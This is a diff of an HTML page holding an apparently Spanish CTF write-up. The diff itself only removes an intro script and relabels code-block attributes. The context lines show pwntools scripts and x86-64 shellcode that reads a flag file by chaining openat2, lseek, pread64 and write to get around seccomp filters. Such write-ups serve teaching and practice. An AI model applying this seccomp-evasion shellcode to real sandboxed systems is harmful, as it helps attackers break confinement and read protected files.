@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -203,7 +202,7 @@ Upload your shellcode.
 <br><h3 class="post-title">Explotación</h3><br>
 
 <p class="plain-text">Sabemos que lo que enviemos se interpretará como instrucciones ensamblador, para comprobarlo enviaremos como shellcode un <code class="language-plaintext highlighter-rouge">int3</code> que actuará como breakpoint en el debugger y algunos <code class="language-plaintext highlighter-rouge">nops</code> extra para asegurarnos que se ejecute correctamente.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> gdb, asm
 
@@ -233,12 +232,12 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Funciones como <code class="language-plaintext highlighter-rouge">open</code> o <code class="language-plaintext highlighter-rouge">openat</code> están limitadas por <code class="language-plaintext highlighter-rouge">seccomp</code> e impiden abrir el archivo, sin embargo no está <code class="language-plaintext highlighter-rouge">openat2</code> así que podemos utilizarla para hacerlo, según documentación el argumento <code class="language-plaintext highlighter-rouge">dirfd</code> podemos establecerlo en <code class="language-plaintext highlighter-rouge">AT_FDCWD</code> o <code class="language-plaintext highlighter-rouge">-100</code> para rutas relativas, el <code class="language-plaintext highlighter-rouge">pathname</code> será el archivo <code class="language-plaintext highlighter-rouge">flag</code> el cual nos interesará leer.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">openat2(</span><span class="no">int</span><span class="p"> dirfd,</span><span class="o"> const</span><span class="no"> char</span><span class="o"> *</span><span class="p">pathname,</span><span class="no"> struct</span><span class="p"> open_how </span><span class="o">*</span><span class="p">how, </span><span class="na">size_t</span><span class="p"> size);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El tercer argumento es una estructura <code class="language-plaintext highlighter-rouge">open_how</code>, podemos establecer todas sus partes a <code class="language-plaintext highlighter-rouge">0</code> indicando modo <code class="language-plaintext highlighter-rouge">O_RDONLY</code>, el tamaño de la estructura es de <code class="language-plaintext highlighter-rouge">24</code> bytes.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">struct</span><span class="na"> open_how</span><span class="p"> {
     </span><span class="no">u64</span><span class="p">  flags;    </span><span class="c1">/* O_* flags */</span><span class="p">
     </span><span class="no">u64</span><span class="p">  mode;     </span><span class="c1">/* Mode for O_{CREAT,TMPFILE} */</span><span class="p">
@@ -247,12 +246,12 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya conocemos los argumentos que debemos establecer, el <code class="language-plaintext highlighter-rouge">size</code> lo establecemos el <code class="language-plaintext highlighter-rouge">0x18</code> o <code class="language-plaintext highlighter-rouge">24</code> que es el tamaño de la estructura <code class="language-plaintext highlighter-rouge">open_how</code>, con ello completamos todo.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">openat2(</span><span class="o">-</span><span class="mi">100</span><span class="p">,</span><span class="s"> "flag"</span><span class="p">, [</span><span class="mi">0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 0</span><span class="p">], </span><span class="mi">0x18</span><span class="p">);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Si lo pasamos a ensamblador se ve de la siguiente forma, guardamos en <code class="language-plaintext highlighter-rouge">rdi</code> el valor <code class="language-plaintext highlighter-rouge">-100</code>, en <code class="language-plaintext highlighter-rouge">rsi</code> un puntero a la string <code class="language-plaintext highlighter-rouge">flag</code>, en <code class="language-plaintext highlighter-rouge">rdx</code> la estructura <code class="language-plaintext highlighter-rouge">open_how</code> y finalmente en <code class="language-plaintext highlighter-rouge">r10</code> la longitud, y en <code class="language-plaintext highlighter-rouge">rax</code> el syscall NR que para <code class="language-plaintext highlighter-rouge">openat2</code> es <code class="language-plaintext highlighter-rouge">0x1b5</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="asm"><div class="highlight"><pre class="highlight">
 <code><span class="o">    xor </span><span class="mi">rdi</span><span class="p">,</span><span class="mi"> rdi</span><span class="c1">    # $rdi = 0x0
     </span><span class="o">push</span><span class="mi"> 0x67616c66</span><span class="c1"> # $rsp = "flag"
     </span><span class="o">mov</span><span class="mi"> rsi</span><span class="p">,</span><span class="mi"> rsp</span><span class="c1">    # $rsi = "flag"
@@ -298,17 +297,17 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Una vez abrimos el archivo, podemos llamar a <code class="language-plaintext highlighter-rouge">lseek</code> para saber la longitud de este.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">lseek(</span><span class="no">int</span><span class="p"> fd,</span><span class="na"> off_t</span><span class="p"> offset,</span><span class="no"> int</span><span class="p"> whence);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El primer argumento es el descriptor del archivo, podemos utilizar el valor de retorno que nos devolvió, el offset lo podemos establecer en <code class="language-plaintext highlighter-rouge">0</code> y whence en <code class="language-plaintext highlighter-rouge">SEE_END</code> o <code class="language-plaintext highlighter-rouge">2</code> indicando el punto de referencia, de esta forma contará desde el inicio hasta el final.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">lseek(</span><span class="mi">4</span><span class="p">,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> 2</span><span class="p">);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos pasarlo a ensamblador, en <code class="language-plaintext highlighter-rouge">rdi</code> guardamos el valor de retorno de <code class="language-plaintext highlighter-rouge">open</code>, en <code class="language-plaintext highlighter-rouge">rsi</code> guardamos <code class="language-plaintext highlighter-rouge">0</code> y en <code class="language-plaintext highlighter-rouge">rdx</code> un <code class="language-plaintext highlighter-rouge">2</code>, ya con ello podemos hacer la <code class="language-plaintext highlighter-rouge">syscall</code> a <code class="language-plaintext highlighter-rouge">lseek</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="asm"><div class="highlight"><pre class="highlight">
 <code><span class="o">    xchg </span><span class="mi">rax</span><span class="p">,</span><span class="mi"> rdi</span><span class="c1">   # $rdi = descriptor
     </span><span class="o">push</span><span class="mi"> 0x2</span><span class="c1">        # whence
     </span><span class="o">pop</span><span class="mi"> rdx</span><span class="c1">         # $rdx = whence
@@ -344,16 +343,16 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Aunque la función <code class="language-plaintext highlighter-rouge">read</code> esta bloqueada podemos usar funciones como <code class="language-plaintext highlighter-rouge">pread64</code>, el primer argumento sigue siendo el descriptor del archivo, el segundo el buffer donde se escribirá el contenido, el tercero la longitud y offset lo podemos establecer a <code class="language-plaintext highlighter-rouge">0</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">pread64(</span><span class="no">int </span><span class="p">fd,</span><span class="no"> void</span><span class="o"> *</span><span class="p">buf,</span><span class="na"> size_t</span><span class="p"> count,</span><span class="na"> off_t</span><span class="p"> offset);</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">pread64(</span><span class="mi">4</span><span class="p">, </span><span class="mi">$rsp</span><span class="p">, </span><span class="mi">0x1a</span><span class="p">,</span><span class="mi"> 0</span><span class="p">);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Lo pasamos a ensamblador, en <code class="language-plaintext highlighter-rouge">rdi</code> ya está el descriptor, en <code class="language-plaintext highlighter-rouge">rsi</code> establecemos la dirección del stack, en <code class="language-plaintext highlighter-rouge">rdx</code> el valor de retorno que recibimos de <code class="language-plaintext highlighter-rouge">lseek</code> y en <code class="language-plaintext highlighter-rouge">r10</code> simplemente <code class="language-plaintext highlighter-rouge">0</code>, en <code class="language-plaintext highlighter-rouge">rax</code> almacenamos el syscall NR de <code class="language-plaintext highlighter-rouge">pread64</code> y la ejecutamos.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="asm"><div class="highlight"><pre class="highlight">
 <code><span class="o">    push </span><span class="mi">rsp</span><span class="c1">        # stack
     </span><span class="o">pop</span><span class="mi"> rsi</span><span class="c1">         # $rsi = buffer
     </span><span class="o">xchg</span><span class="mi"> rdx</span><span class="p">,</span><span class="mi"> rax</span><span class="c1">   # $rdx = len
@@ -393,16 +392,16 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Finalmente podemos usar la función <code class="language-plaintext highlighter-rouge">write</code> para mostrar el contenido de la <code class="language-plaintext highlighter-rouge">flag</code>, aqui el primer argumento es el descriptor que podemos establecer en <code class="language-plaintext highlighter-rouge">2</code> para la salida, luego lo que queremos enviar a el en este caso será el contenido del registro <code class="language-plaintext highlighter-rouge">rsp</code> donde almacenamos el contenido del archivo y el último la longitud del archivo.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">write(</span><span class="no">int</span><span class="p"> fd,</span><span class="o"> const</span><span class="no"> void</span><span class="p"> buf[.count],</span><span class="na"> size_t </span><span class="p">count);</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="p">write(</span><span class="mi">2</span><span class="p">,</span><span class="mi"> $rsp</span><span class="p">,</span><span class="mi"> 0x1a</span><span class="p">);</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al pasarlo a un shellcode solo nos queda modificar el descriptor, el resto de los argumentos ya están establecidos antes de hacer la syscall hacia <code class="language-plaintext highlighter-rouge">write</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="asm"><div class="highlight"><pre class="highlight">
 <code><span class="o">    push</span><span class="mi"> 0x2</span><span class="c1">        # descriptor
     </span><span class="o">pop</span><span class="mi"> rdi</span><span class="c1">         # $rdi = descriptor
     </span><span class="o">push</span><span class="mi"> 0x1</span><span class="c1">        # write()
@@ -426,7 +425,7 @@ shell.interactive()</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">El exploit final usa funciones alternativas para leer el archivo y no tener problemas con <code class="language-plaintext highlighter-rouge">seccomp</code>, abre el archivo con <code class="language-plaintext highlighter-rouge">openat2</code>, calcula la longitud con <code class="language-plaintext highlighter-rouge">lseek</code> y lo lee con <code class="language-plaintext highlighter-rouge">pread64</code>, finalmente muestra con <code class="language-plaintext highlighter-rouge">write</code> el contenido de esta hacia la terminal.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, asm
 
